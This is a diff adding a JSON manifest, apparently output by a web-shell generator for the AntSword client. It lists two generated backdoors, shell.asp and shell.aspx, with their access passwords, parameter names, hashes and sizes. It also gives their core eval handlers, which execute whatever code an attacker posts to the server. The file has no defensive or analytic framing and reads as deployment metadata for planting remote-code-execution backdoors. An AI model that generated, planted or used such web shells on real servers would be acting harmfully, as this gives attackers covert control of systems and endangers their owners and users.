@@ -1,0 +1,30 @@
+{
+  "generated_at": "2026-12-11T19:08:17+08:00",
+  "client": "AntSword v2.x (core protocol verified against master / v2.1.16)",
+  "asp": {
+    "file": "shell.asp",
+    "type": "ASP",
+    "pwd": "aulL0WTb",
+    "encoder": "default",
+    "vars": [
+      "fbKSZkZ",
+      "zHZgnkF"
+    ],
+    "handler": "Eval(Request(pwd))",
+    "sha256": "e610b9c7ea2b377ddf22f50f530d6b55562ba5c019d4b4fbff293d258980212b",
+    "size": 174
+  },
+  "aspx": {
+    "file": "shell.aspx",
+    "type": "ASPX",
+    "pwd": "meUsNIDV",
+    "encoder": "default",
+    "vars": [
+      "bfIdYAn",
+      "nJ8daJY"
+    ],
+    "handler": "eval(Request.Form.Get(pwd), \"unsafe\")",
+    "sha256": "36fa778c1f6ed36b313fcd5ea03414d466845ab1c34cf3b7dc0671a7426eb3a5",
+    "size": 179
+  }
+}
